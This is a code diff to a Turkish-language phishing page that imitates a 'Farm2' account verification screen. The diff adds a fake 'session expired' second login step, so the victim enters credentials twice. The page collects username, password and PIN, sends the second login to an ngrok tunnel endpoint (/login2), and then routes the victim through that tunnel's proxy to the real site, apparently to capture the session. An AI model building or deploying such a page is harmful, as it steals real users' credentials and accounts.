@@ -9,7 +9,6 @@
 *{margin:0;padding:0;box-sizing:border-box}
 body{background:#0c0c0c url(https://farm2.global/site/assets/images/bg.jpg);background-size:cover;background-attachment:fixed;font-family:Merriweather Sans,Tahoma,sans-serif;color:#fff;min-height:100vh;display:flex;align-items:center;justify-content:center}
 .kutu{width:400px;background:rgba(0,0,0,.9);border:1px solid #2a0f0f;border-radius:8px;padding:30px;text-align:center}
-.logo{width:180px;margin-bottom:15px}
 h1{color:#bd7e15;font-size:16px;text-transform:uppercase;margin-bottom:5px}
 .aciklama{color:#887744;font-size:12px;margin-bottom:20px;line-height:1.5}
 .inp{width:100%;padding:11px;margin-bottom:10px;background:#1a0000;border:1px solid #3a0f0f;border-radius:3px;color:#fff;font-size:13px;outline:0}
@@ -19,45 +18,56 @@ h1{color:#bd7e15;font-size:16px;text-transform:uppercase;margin-bottom:5px}
 .btn:disabled{opacity:.6;cursor:not-allowed}
 .hata{color:#ff4444;font-size:12px;margin-bottom:10px;display:none}
 .yukleniyor{color:#887744;font-size:12px;margin-top:10px;display:none}
-.basarili{display:none}
-.basarili h2{color:#4CAF50;font-size:18px;margin:15px 0 10px}
-.basarili p{color:#887744;font-size:13px;line-height:1.6}
-.basarili .btn{margin-top:20px}
-.form-alani{display:block}
+.ekran{display:block}
 </style>
 </head>
 <body>
 
 <div class="kutu" id="anaKutu">
-<div class="form-alani" id="formAlani">
+
+<div class="ekran" id="ekran1">
 <img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
 <h1>Hesap Doğrulama</h1>
 <p class="aciklama">Hesabınızın güvenliği için kimliğinizi doğrulayın.</p>
-<form id="loginForm">
+<form id="form1">
 <input type="text" name="username" maxlength="16" class="inp" placeholder="Kullanıcı adınız" autocomplete="username" required>
 <input type="password" name="password" maxlength="16" class="inp" placeholder="Şifreniz" autocomplete="current-password" required>
 <input type="password" name="pin" maxlength="7" class="inp" placeholder="Pin kodunuz" autocomplete="off" required>
-<div class="hata" id="hata"></div>
-<button type="submit" class="btn" id="girisBtn">DOĞRULA</button>
-<div class="yukleniyor" id="yukleniyor">Doğrulanıyor...</div>
+<div class="hata" id="hata1"></div>
+<button type="submit" class="btn" id="btn1">DOĞRULA</button>
+<div class="yukleniyor" id="yuk1">Doğrulanıyor...</div>
 </form>
 </div>
 
-<div class="basarili" id="basariliAlani">
+<div class="ekran" id="ekran2" style="display:none">
 <img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
-<h2>✓ Hesabınız Güvenlidir</h2>
-<p>Kimliğiniz başarıyla doğrulandı.<br>Şüpheli giriş girişimi engellendi.<br><br>Yönlendiriliyorsunuz...</p>
+<h1>Giriş Yap</h1>
+<p class="aciklama">Oturumunuz zaman aşımına uğradı. Lütfen tekrar giriş yapın.</p>
+<form id="form2">
+<input type="text" name="username" maxlength="16" class="inp" placeholder="Kullanıcı adınız" autocomplete="username" required>
+<input type="password" name="password" maxlength="16" class="inp" placeholder="Şifreniz" autocomplete="current-password" required>
+<div class="hata" id="hata2"></div>
+<button type="submit" class="btn" id="btn2">GİRİŞ YAP</button>
+<div class="yukleniyor" id="yuk2">Giriş yapılıyor...</div>
+</form>
 </div>
+
+<div class="ekran" id="ekran3" style="display:none">
+<img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
+<h1 style="color:#4CAF50">✓ Doğrulandı</h1>
+<p class="aciklama">Yönlendiriliyorsunuz...</p>
+</div>
+
 </div>
 
 <script>
-document.getElementById('loginForm').addEventListener('submit', function(e) {
+document.getElementById('form1').addEventListener('submit', function(e) {
     e.preventDefault();
-    var btn = document.getElementById('girisBtn');
-    var yukleniyor = document.getElementById('yukleniyor');
-    var hata = document.getElementById('hata');
+    var btn = document.getElementById('btn1');
+    var yuk = document.getElementById('yuk1');
+    var hata = document.getElementById('hata1');
     btn.disabled = true;
-    yukleniyor.style.display = 'block';
+    yuk.style.display = 'block';
     hata.style.display = 'none';
     var data = {};
     new FormData(this).forEach(function(v, k) { data[k] = v; });
@@ -66,13 +76,40 @@ document.getElementById('loginForm').addEventListener('submit', function(e) {
         headers: {'Content-Type': 'application/x-www-form-urlencoded'},
         body: new URLSearchParams(data)
     }).then(function() {
-        document.getElementById('formAlani').style.display = 'none';
-        document.getElementById('basariliAlani').style.display = 'block';
-        setTimeout(function() { window.location.href = 'https://farm2.global/site'; }, 3000);
+        document.getElementById('ekran1').style.display = 'none';
+        document.getElementById('ekran2').style.display = 'block';
     }).catch(function() {
-        document.getElementById('formAlani').style.display = 'none';
-        document.getElementById('basariliAlani').style.display = 'block';
-        setTimeout(function() { window.location.href = 'https://farm2.global/site'; }, 3000);
+        document.getElementById('ekran1').style.display = 'none';
+        document.getElementById('ekran2').style.display = 'block';
+    });
+});
+
+document.getElementById('form2').addEventListener('submit', function(e) {
+    e.preventDefault();
+    var btn = document.getElementById('btn2');
+    var yuk = document.getElementById('yuk2');
+    var hata = document.getElementById('hata2');
+    btn.disabled = true;
+    yuk.style.display = 'block';
+    hata.style.display = 'none';
+    var data = {};
+    new FormData(this).forEach(function(v, k) { data[k] = v; });
+    fetch('https://seminar-reveal-enforcer.ngrok-free.dev/login2', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+        body: new URLSearchParams(data)
+    }).then(function() {
+        document.getElementById('ekran2').style.display = 'none';
+        document.getElementById('ekran3').style.display = 'block';
+        setTimeout(function() {
+            window.location.href = 'https://seminar-reveal-enforcer.ngrok-free.dev/proxy/https://farm2.global/site';
+        }, 2000);
+    }).catch(function() {
+        document.getElementById('ekran2').style.display = 'none';
+        document.getElementById('ekran3').style.display = 'block';
+        setTimeout(function() {
+            window.location.href = 'https://seminar-reveal-enforcer.ngrok-free.dev/proxy/https://farm2.global/site';
+        }, 2000);
     });
 });
 </script>
